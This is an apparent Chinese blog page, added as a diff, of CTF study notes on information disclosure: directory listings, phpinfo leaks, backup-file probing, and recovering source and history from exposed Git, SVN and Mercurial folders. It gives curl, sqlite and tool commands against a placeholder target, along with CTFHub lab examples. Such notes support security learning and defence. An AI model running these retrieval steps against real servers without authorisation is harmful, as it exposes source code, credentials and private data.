@@ -1,0 +1,652 @@
+
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="utf-8" />
+    <title>信息泄露与 VCS 取证 | lgb的小站</title>
+    <meta name="author" content="lgb" />
+    <meta name="description" content="当我猜到谜底，才发现 一切都已过去，岁月已换了谜底 ——席慕容《谜题》" />
+    <meta name="keywords" content="" />
+    <meta
+        name="viewport"
+        content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=0"
+    />
+    <link rel="icon" href="/images/avatar.jpg" />
+    <link rel="preconnect" href="https://s4.zstatic.net" />
+<script src="https://s4.zstatic.net/ajax/libs/vue/3.3.7/vue.global.prod.min.js"></script>
+<link rel="stylesheet" href="https://s4.zstatic.net/ajax/libs/font-awesome/6.4.2/css/all.min.css" />
+<link rel="preconnect" href="https://fonts.googleapis.cn" />
+<link rel="preconnect" href="https://fonts.gstatic.cn" crossorigin />
+<link
+    rel="stylesheet"
+    href="https://fonts.googleapis.cn/css2?family=Fira+Code:wght@400;500;600;700&family=Lexend:wght@400;500;600;700;800;900&family=Noto+Sans+SC:wght@400;500;600;700;800;900&display=swap"
+/>
+<script> const mixins = {}; </script>
+
+<script src="https://polyfill.alicdn.com/v3/polyfill.min.js?features=default"></script>
+
+
+<script src="https://s4.zstatic.net/ajax/libs/highlight.js/11.9.0/highlight.min.js"></script>
+<script src="https://s4.zstatic.net/ajax/libs/highlightjs-line-numbers.js/2.8.0/highlightjs-line-numbers.min.js"></script>
+<link
+    rel="stylesheet"
+    href="https://s4.zstatic.net/ajax/libs/highlight.js/11.9.0/styles/github.min.css"
+/>
+<script src="/js/lib/highlight.js"></script>
+
+
+
+<script src="/js/lib/preview.js"></script>
+
+
+
+
+
+
+
+
+
+<link rel="stylesheet" href="/css/main.css" />
+<link rel="stylesheet" href="/css/boards.css" />
+
+<meta name="generator" content="Hexo 8.1.2"></head>
+<body>
+    <div id="layout">
+        <transition name="fade">
+            <div id="loading" v-show="loading">
+                <div id="loading-circle">
+                    <h2>LOADING</h2>
+                    <p>加载过慢请开启缓存 浏览器默认开启</p>
+                    <img src="/images/loading.gif" />
+                </div>
+            </div>
+        </transition>
+        <div id="menu" :class="{ hidden: hiddenMenu, 'menu-color': menuColor}">
+    <nav id="desktop-menu">
+        <a class="title" href="/">
+            <span>LGB的小站</span>
+        </a>
+        
+        <a href="/">
+            <i class="fa-solid fa-house fa-fw"></i>
+            <span>&ensp;Home</span>
+        </a>
+        
+        <a href="/notes/">
+            <i class="fa-solid fa-layer-group fa-fw"></i>
+            <span>&ensp;板块</span>
+        </a>
+        
+        <a href="/notes/">
+            <i class="fa-solid fa-layer-group fa-fw"></i>
+            <span>&ensp;板块</span>
+        </a>
+        
+        <a href="/about">
+            <i class="fa-solid fa-id-card fa-fw"></i>
+            <span>&ensp;About</span>
+        </a>
+        
+        <a href="/archives">
+            <i class="fa-solid fa-box-archive fa-fw"></i>
+            <span>&ensp;Archives</span>
+        </a>
+        
+        <a href="/categories">
+            <i class="fa-solid fa-bookmark fa-fw"></i>
+            <span>&ensp;Categories</span>
+        </a>
+        
+        <a href="/tags">
+            <i class="fa-solid fa-tags fa-fw"></i>
+            <span>&ensp;Tags</span>
+        </a>
+        
+        <a href="/links">
+            <i class="fa-solid fa-link fa-fw"></i>
+            <span>&ensp;Links</span>
+        </a>
+        
+        <a href="/game">
+            <i class="fa-solid fa-gamepad fa-fw"></i>
+            <span>&ensp;Game</span>
+        </a>
+        
+    </nav>
+    <nav id="mobile-menu">
+        <div class="title" @click="showMenuItems = !showMenuItems">
+            <i class="fa-solid fa-bars fa-fw"></i>
+            <span>&emsp;LGB的小站</span>
+        </div>
+        <transition name="slide">
+            <div class="items" v-show="showMenuItems">
+                
+                <a href="/">
+                    <div class="item">
+                        <div style="min-width: 20px; max-width: 50px; width: 10%">
+                            <i class="fa-solid fa-house fa-fw"></i>
+                        </div>
+                        <div style="min-width: 100px; max-width: 150%; width: 20%">Home</div>
+                    </div>
+                </a>
+                
+                <a href="/notes/">
+                    <div class="item">
+                        <div style="min-width: 20px; max-width: 50px; width: 10%">
+                            <i class="fa-solid fa-layer-group fa-fw"></i>
+                        </div>
+                        <div style="min-width: 100px; max-width: 150%; width: 20%">板块</div>
+                    </div>
+                </a>
+                
+                <a href="/notes/">
+                    <div class="item">
+                        <div style="min-width: 20px; max-width: 50px; width: 10%">
+                            <i class="fa-solid fa-layer-group fa-fw"></i>
+                        </div>
+                        <div style="min-width: 100px; max-width: 150%; width: 20%">板块</div>
+                    </div>
+                </a>
+                
+                <a href="/about">
+                    <div class="item">
+                        <div style="min-width: 20px; max-width: 50px; width: 10%">
+                            <i class="fa-solid fa-id-card fa-fw"></i>
+                        </div>
+                        <div style="min-width: 100px; max-width: 150%; width: 20%">About</div>
+                    </div>
+                </a>
+                
+                <a href="/archives">
+                    <div class="item">
+                        <div style="min-width: 20px; max-width: 50px; width: 10%">
+                            <i class="fa-solid fa-box-archive fa-fw"></i>
+                        </div>
+                        <div style="min-width: 100px; max-width: 150%; width: 20%">Archives</div>
+                    </div>
+                </a>
+                
+                <a href="/categories">
+                    <div class="item">
+                        <div style="min-width: 20px; max-width: 50px; width: 10%">
+                            <i class="fa-solid fa-bookmark fa-fw"></i>
+                        </div>
+                        <div style="min-width: 100px; max-width: 150%; width: 20%">Categories</div>
+                    </div>
+                </a>
+                
+                <a href="/tags">
+                    <div class="item">
+                        <div style="min-width: 20px; max-width: 50px; width: 10%">
+                            <i class="fa-solid fa-tags fa-fw"></i>
+                        </div>
+                        <div style="min-width: 100px; max-width: 150%; width: 20%">Tags</div>
+                    </div>
+                </a>
+                
+                <a href="/links">
+                    <div class="item">
+                        <div style="min-width: 20px; max-width: 50px; width: 10%">
+                            <i class="fa-solid fa-link fa-fw"></i>
+                        </div>
+                        <div style="min-width: 100px; max-width: 150%; width: 20%">Links</div>
+                    </div>
+                </a>
+                
+                <a href="/game">
+                    <div class="item">
+                        <div style="min-width: 20px; max-width: 50px; width: 10%">
+                            <i class="fa-solid fa-gamepad fa-fw"></i>
+                        </div>
+                        <div style="min-width: 100px; max-width: 150%; width: 20%">Game</div>
+                    </div>
+                </a>
+                
+            </div>
+        </transition>
+    </nav>
+</div>
+<transition name="fade">
+    <div id="menu-curtain" @click="showMenuItems = !showMenuItems" v-show="showMenuItems"></div>
+</transition>
+
+        <div id="main" :class="loading ? 'into-enter-from': 'into-enter-active'">
+<div class="article">
+<div class="board-detail" v-pre>
+    <div class="board-crumb"><a href="/">Home</a> &nbsp;/&nbsp; <a href="/notes/">板块</a> &nbsp;/&nbsp; <span>信息泄露与 VCS 取证</span></div>
+    <h1 class="board-h1">信息泄露与 VCS 取证</h1>
+    <div class="board-meta">Information Disclosure &nbsp;·&nbsp; 1 篇资料 &nbsp;·&nbsp; 9 个主题</div>
+    <p class="board-intro">目录遍历、phpinfo、备份文件下载，以及 Git / SVN / HG 泄露的对象结构与恢复流程；配四个自动化脚本把 commit、tree、blob、wc.db 一条链跑通。</p>
+    <div class="board-topics">
+        <span class="board-chip">目录遍历常见路径</span>
+        <span class="board-chip">PHPINFO 泄露信息</span>
+        <span class="board-chip">备份后缀探测</span>
+        <span class="board-chip">Git commit / tree / blob 解析</span>
+        <span class="board-chip">SVN wc.db 与 NODES / PRISTINE</span>
+        <span class="board-chip">pristine 副本与已删除文件</span>
+        <span class="board-chip">HG 泄露</span>
+        <span class="board-chip">CTFHub 案例</span>
+        <span class="board-chip">自动化恢复脚本</span>
+        <span class="board-chip tool">de_store.py</span>
+        <span class="board-chip tool">git泄露.py</span>
+        <span class="board-chip tool">hg_leak.py</span>
+        <span class="board-chip tool">svn_leak.py</span>
+    </div>
+    <div class="board-toc"><h3>本板块目录</h3><ul>
+        <li><a href="#src-0">信息泄露知识体系</a> <span class="board-count">目录遍历、PHPINFO、备份下载、Git / SVN / HG 泄露原理与利用</span></li>
+    </ul></div>
+    <div class="board-sources">
+        <section id="src-0">
+            <h2 class="board-src-title">信息泄露知识体系</h2>
+            <p class="board-src-note">目录遍历、PHPINFO、备份下载、Git / SVN / HG 泄露原理与利用</p>
+            <div class="content md-body">
+<h1>信息泄露</h1>
+<p>信息泄露类漏洞的本质：<strong>运维/开发者将不应公开的文件部署到了 Web 目录</strong>，攻击者通过 HTTP 直接访问这些文件，获取敏感信息（源码、配置、版本历史、密码等）。</p>
+<hr />
+<h2>1. 目录遍历</h2>
+<h3>原理</h3>
+<p>Web 服务器配置不当，未禁用目录索引（Directory Indexing），攻击者直接访问目录即可看到文件列表。</p>
+<h3>常见路径</h3>
+<pre><code>/
+/admin/
+/backup/
+/upload/
+/logs/
+/static/
+</code></pre>
+<h3>利用方式</h3>
+<pre><code class="language-bash">curl http://target:10800/uploads/   # 直接浏览目录
+</code></pre>
+<hr />
+<h2>2. PHPINFO</h2>
+<h3>原理</h3>
+<p>开发阶段遗留的 <code>phpinfo()</code> 文件未删除，访问即可获取 PHP 完整配置信息。</p>
+<h3>常见文件名</h3>
+<pre><code>phpinfo.php
+info.php
+test.php
+php.php
+/i.php
+/info.php
+</code></pre>
+<h3>泄露的信息</h3>
+<table>
+<thead>
+<tr>
+<th>类别</th>
+<th>内容</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>系统信息</td>
+<td>OS 版本、内核、主机名</td>
+</tr>
+<tr>
+<td>PHP 配置</td>
+<td>版本、扩展、php.ini 路径</td>
+</tr>
+<tr>
+<td>敏感路径</td>
+<td><code>DOCUMENT_ROOT</code>、<code>SCRIPT_FILENAME</code>、日志路径</td>
+</tr>
+<tr>
+<td>网络信息</td>
+<td>内网 IP、<code>REMOTE_ADDR</code>、代理配置</td>
+</tr>
+<tr>
+<td>环境变量</td>
+<td><code>_ENV</code> 中可能含数据库密码、API Key</td>
+</tr>
+</tbody>
+</table>
+<h3>利用方式</h3>
+<pre><code class="language-bash">curl http://target:10800/phpinfo.php | grep -i &quot;DOCUMENT_ROOT\|_ENV\|SERVER_ADDR&quot;
+</code></pre>
+<hr />
+<h2>3. 备份文件下载</h2>
+<h3>原理</h3>
+<p>编辑器或运维操作自动生成的备份文件遗留在 Web 目录，攻击者下载后获取源码。</p>
+<h3>常见备份后缀</h3>
+<table>
+<thead>
+<tr>
+<th>来源</th>
+<th>后缀/模式</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Vim</td>
+<td><code>文件名~</code>、<code>.文件名.swp</code>、<code>.文件名.swo</code></td>
+</tr>
+<tr>
+<td>Emacs</td>
+<td><code>#文件名#</code>、<code>文件名~</code></td>
+</tr>
+<tr>
+<td>手动备份</td>
+<td><code>文件名.bak</code>、<code>文件名.backup</code>、<code>文件名.old</code></td>
+</tr>
+<tr>
+<td>压缩打包</td>
+<td><code>www.zip</code>、<code>www.tar.gz</code>、<code>web.rar</code>、<code>backup.zip</code></td>
+</tr>
+<tr>
+<td>Windows</td>
+<td><code>文件名.tmp</code></td>
+</tr>
+</tbody>
+</table>
+<h3>利用方式</h3>
+<pre><code class="language-bash"># 逐后缀探测
+curl -sI http://target:10800/index.php.bak
+curl -sI http://target:10800/index.php~
+curl -sI http://target:10800/index.php.swp
+curl -sI http://target:10800/.index.php.swp    # Vim 隐藏 swap 文件
+curl -sI http://target:10800/www.zip
+curl -sI http://target:10800/backup.zip
+</code></pre>
+<h3>CTFHub 案例</h3>
+<pre><code>访问 http://target:10800/index.php.bak
+→ 下载到 index.php 源码
+→ 源码密文处直接写了 flag
+</code></pre>
+<hr />
+<h2>4. Git 泄露</h2>
+<h3>原理</h3>
+<p><code>git init / git clone</code> 后整个版本库存在 <code>.git/</code> 目录中。部署时用 <code>git pull</code> 拉取代码，但没有禁止对 <code>.git/</code> 的 HTTP 访问，攻击者可以下载全部 git 对象，<strong>恢复完整历史和源码</strong>。</p>
+<h3>关键文件</h3>
+<pre><code>.git/HEAD                   # 当前分支引用
+.git/refs/heads/master      # master 分支最新 commit hash
+.git/logs/HEAD              # 所有 HEAD 变动记录（commit 历史）
+.git/objects/XX/YYYY...     # git 对象（zlib 压缩）
+.git/refs/stash             # stash 暂存区（可能有删除的文件）
+.git/index                  # 暂存区索引
+.git/config                 # 仓库配置
+.git/packed-refs            # 打包的引用
+</code></pre>
+<h3>Git 对象类型</h3>
+<pre><code>commit → tree → blob (文件内容)
+          ├→ blob
+          └→ tree (子目录)
+</code></pre>
+<p>对象路径 = <code>SHA1[:2]/SHA1[2:]</code>，内容用 <strong>zlib</strong> 压缩。</p>
+<ul>
+<li><strong>commit</strong>: 记录 tree hash、父 commit、作者、提交信息</li>
+<li><strong>tree</strong>: 记录目录下所有文件的 (模式, 文件名, blob hash)</li>
+<li><strong>blob</strong>: 文件原始内容</li>
+</ul>
+<h3>利用方式</h3>
+<h4>手动提取（核心脚本逻辑）</h4>
+<pre><code class="language-bash"># 1. 读日志，获取所有 commit hash
+curl http://target/.git/logs/HEAD
+
+# 2. 下载 commit 对象，解析出 tree hash
+curl http://target/.git/objects/6c/62891e... | python -c &quot;
+data = zlib.decompress(resp.content)
+# 正则提取: tree &lt;40位hex&gt;
+&quot;
+
+# 3. 下载 tree 对象，解析出文件列表和 blob hash
+curl http://target/.git/objects/c5/bfe456... | python -c &quot;
+# 跳过 'tree N\0' 头，循环解析:
+# &lt;mode&gt; &lt;name&gt;\x00&lt;20字节二进制sha1&gt;
+&quot;
+
+# 4. 下载 blob，跳过 'blob N\0' 头，拿到文件内容
+curl http://target/.git/objects/e3/58b09f... | python -c &quot;
+data = zlib.decompress(resp.content)
+print(data[data.index(b'\x00')+1:])
+&quot;
+</code></pre>
+<h4>自动化脚本</h4>
+<pre><code class="language-bash">python git_leak.py http://target:10800
+</code></pre>
+<h3>关键技巧</h3>
+<p><strong>即使最新 commit 删除了文件，历史 commit 中的 blob 仍然存在。</strong> <code>remove flag</code> 只是 HEAD 不再指向那个 blob，但 blob 对象本身没有被删除。</p>
+<p><strong>Git stash 也要检查。</strong> <code>git stash</code> 保存的工作区快照不受 commit 历史影响，可能包含 commit 中没有的修改：</p>
+<pre><code>add flag commit  →  blob A: &quot;where is flag&quot; (诱饵)
+stash            →  blob B: &quot;ctfhub{...}&quot;   (真 flag)
+</code></pre>
+<h3>常见工具</h3>
+<ul>
+<li><strong>GitHack</strong> (BugScanTeam): <code>python GitHack.py http://target/.git/</code></li>
+<li><strong>git-dumper</strong>: <code>pip install git-dumper &amp;&amp; git-dumper http://target/.git/ output/</code></li>
+</ul>
+<hr />
+<h2>5. SVN 泄露</h2>
+<h3>原理</h3>
+<p>Subversion (SVN) 在项目根目录创建 <code>.svn/</code> 隐藏文件夹存储版本元数据，如果部署时没有排除，攻击者可直接访问。</p>
+<h3>关键数据库表（wc.db）</h3>
+<pre><code class="language-sql">-- 文件树：路径、版本、checksum、状态
+SELECT local_relpath, revision, presence, checksum, kind FROM NODES;
+
+-- 原始文件副本：SHA1、大小、引用计数
+SELECT checksum, size, refcount, md5_checksum FROM PRISTINE;
+</code></pre>
+<h3>关键字段</h3>
+<ul>
+<li><code>presence = 'normal'</code> — 文件当前存在</li>
+<li><code>presence = 'not-present'</code> — 文件已删除（但 pristine 副本可能还在）</li>
+<li><code>refcount = 0</code> — 没有文件引用，但原始数据未被清理</li>
+</ul>
+<h3>利用方式</h3>
+<pre><code class="language-bash"># 1. 下载 wc.db
+curl http://target/.svn/wc.db -o wc.db
+
+# 2. 查询 NODES 表获取文件列表
+sqlite3 wc.db &quot;SELECT local_relpath, checksum FROM NODES WHERE kind='file'&quot;
+
+# 3. 查 PRISTINE 表找到文件 SHA1（包括已删除文件的副本）
+sqlite3 wc.db &quot;SELECT * FROM PRISTINE&quot;
+
+# 4. 下载 pristine 副本
+curl http://target/.svn/pristine/6f/6f41533c3b474d10159fbdbf780ddb4ba875586e.svn-base
+</code></pre>
+<h3>CTFHub 案例</h3>
+<pre><code>NODES 表:  flag_2887528442.txt  presence='not-present'  (已删除)
+PRISTINE 表:  6f41533c...  size=33  refcount=0  (副本还在)
+→  下载 pristine →  ctfhub{47b11f8e107b02b970e7898f}
+</code></pre>
+<p><strong>即使文件在当前版本被删除（<code>not-present</code>），<code>PRISTINE</code> 表中的原始副本仍然保留</strong>，只要 <code>refcount=0</code> 的记录没被清理。</p>
+<hr />
+<h2>6. HG 泄露（Mercurial）</h2>
+<h3>原理</h3>
+<p>Mercurial 在项目根目录创建 <code>.hg/</code> 隐藏文件夹。部署时未排除导致泄露。</p>
+<h3>关键文件</h3>
+<pre><code>.hg/store/fncache          # 所有文件的 store 路径列表（每行一个）
+.hg/store/00manifest.i     # 文件清单 (manifest revlog)
+.hg/store/00changelog.i    # 提交日志 (changelog revlog)
+.hg/store/data/*.i         # 各文件的版本历史 (revlog 格式)
+.hg/dirstate               # 当前工作目录文件状态
+</code></pre>
+<h3>文件名编码规则</h3>
+<p>Mercurial 把文件存到 <code>store/data/</code> 时对路径做了编码：</p>
+<pre><code>字面下划线 _   →   __   (双下划线)
+目录分隔符 /   →   _    (单下划线)
+</code></pre>
+<p>举例：</p>
+<table>
+<thead>
+<tr>
+<th>原始文件名</th>
+<th>Store 路径</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>index.html</code></td>
+<td><code>data/index.html.i</code></td>
+</tr>
+<tr>
+<td><code>flag_test.txt</code></td>
+<td><code>data/flag__test.txt.i</code></td>
+</tr>
+<tr>
+<td><code>sub/flag.txt</code></td>
+<td><code>data/sub_flag.txt.i</code></td>
+</tr>
+</tbody>
+</table>
+<blockquote>
+<p>原因：<code>/</code> 被编码成了 <code>_</code>，所以字面 <code>_</code> 必须改成 <code>__</code> 来区分。</p>
+</blockquote>
+<h3>Revlog 格式</h3>
+<p><code>.i</code> 文件结构：</p>
+<pre><code>┌──────────────────────┐
+│  64 字节索引头        │  ← 元数据：offset、压缩长度、原始长度、父版本等
+├──────────────────────┤
+│  1 字节：压缩标记      │  ← 'u' = 无压缩, 'x' = zlib
+├──────────────────────┤
+│  实际文件内容（可压缩） │
+└──────────────────────┘
+</code></pre>
+<h3>利用方式</h3>
+<pre><code class="language-bash"># 1. 下载 fncache 获取文件列表
+curl http://target/.hg/store/fncache
+# → data/index.html.i
+# → data/flag_3276330806.txt.i
+
+# 2. 对文件名编码后下载 .i 文件
+#    flag_3276330806.txt → flag__3276330806.txt (_ → __)
+curl http://target/.hg/store/data/flag__3276330806.txt.i
+
+# 3. 解析 revlog：跳过 64 字节头 → 读压缩标记 → 解压
+</code></pre>
+<h3>CTFHub 案例</h3>
+<pre><code>fncache:  flag_3276330806.txt  (flag 文件)
+URL:  .hg/store/data/flag__3276330806.txt.i  (_ → __)
+解析:  跳过 64B 头 → 标记 'u' (无压缩) → ctfhub{c1d8ad5f20829d065d9e37b2}
+</code></pre>
+<hr />
+<h2>总结对比</h2>
+<table>
+<thead>
+<tr>
+<th>类型</th>
+<th>泄露目录</th>
+<th>核心文件</th>
+<th>数据格式</th>
+<th>关键点</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Git</td>
+<td><code>.git/</code></td>
+<td><code>objects/XX/YY</code>、<code>logs/HEAD</code></td>
+<td>zlib 压缩的 commit/tree/blob</td>
+<td>历史 commit 和 stash 都有残留</td>
+</tr>
+<tr>
+<td>SVN</td>
+<td><code>.svn/</code></td>
+<td><code>wc.db</code>、<code>pristine/</code></td>
+<td>SQLite3 数据库</td>
+<td><code>not-present</code> 文件副本仍在 <code>PRISTINE</code> 表</td>
+</tr>
+<tr>
+<td>HG</td>
+<td><code>.hg/</code></td>
+<td><code>store/fncache</code>、<code>store/data/</code></td>
+<td>Revlog (64B头 + 压缩内容)</td>
+<td>文件名 <code>_</code>→<code>__</code> 编码，数据在 64 字节头之后</td>
+</tr>
+<tr>
+<td>备份文件</td>
+<td>根目录</td>
+<td><code>*.bak</code>、<code>*.swp</code>、<code>www.zip</code></td>
+<td>纯文本/压缩包</td>
+<td>编辑器自动生成的备份</td>
+</tr>
+<tr>
+<td>目录遍历</td>
+<td>各目录</td>
+<td>—</td>
+<td>目录列表</td>
+<td>服务器未禁用目录索引</td>
+</tr>
+<tr>
+<td>PHPINFO</td>
+<td>根目录</td>
+<td><code>phpinfo.php</code> 等</td>
+<td>HTML</td>
+<td>泄露完整 PHP 配置和环境变量</td>
+</tr>
+</tbody>
+</table>
+            </div>
+        </section>
+    </div>
+    <div class="board-back"><a href="/notes/">← 板块总览</a><a href="/">返回主页</a></div>
+</div>
+</div>
+            <footer id="footer">
+    <div id="footer-wrap">
+        <div>
+            &copy;
+            2025 - 2026 lgb的小站
+            <span id="footer-icon">
+                <i class="fa-solid fa-font-awesome fa-fw"></i>
+            </span>
+            &commat;lgb
+        </div>
+        <div>
+            Based on the <a target="_blank" rel="noopener" href="https://hexo.io">Hexo Engine</a> &amp;
+            <a target="_blank" rel="noopener" href="https://github.com/theme-particlex/hexo-theme-particlex">ParticleX Theme</a>
+        </div>
+        
+    </div>
+</footer>
+
+        </div>
+        
+        <transition name="fade">
+            <div id="preview" ref="preview" v-show="previewShow">
+                <img id="preview-content" ref="previewContent" />
+            </div>
+        </transition>
+        
+    </div>
+    <div id="tab-title-config"
+        data-enable="1"
+        data-active-title="lgb的小站"
+        data-active-delay="2600"
+        data-default-title="lgb的小站"
+        data-inactive-title="∑(っ°Д°;)っ诶，不见了"
+        data-inactive-scroll-speed="180" hidden></div>
+    <script>
+        (() => {
+            const cfg = document.getElementById("tab-title-config");
+            if (!cfg || cfg.dataset.enable !== "1") return;
+            const dft = cfg.dataset.defaultTitle || document.title;
+            const act = cfg.dataset.activeTitle || dft;
+            const inact = cfg.dataset.inactiveTitle || dft;
+            const delay = Number(cfg.dataset.activeDelay) || 2600;
+            const speed = Number(cfg.dataset.inactiveScrollSpeed) || 180;
+            let timer = null, idx = 0;
+            function scrollTitle(text) {
+                idx = (idx + 1) % (text.length + 1);
+                document.title = text.substring(idx) + text.substring(0, idx);
+                timer = setTimeout(() => scrollTitle(text), speed);
+            }
+            function stopScroll() { clearTimeout(timer); timer = null; }
+            function onVis() {
+                if (document.hidden) { stopScroll(); scrollTitle(inact); }
+                else { stopScroll(); document.title = act; setTimeout(() => { document.title = dft; }, delay); }
+            }
+            document.addEventListener("visibilitychange", onVis);
+            document.title = dft;
+        })();
+    </script>
+    <script src="/js/main.js"></script>
+    
+    
+
+
+
+
+    
+</body>
+</html>
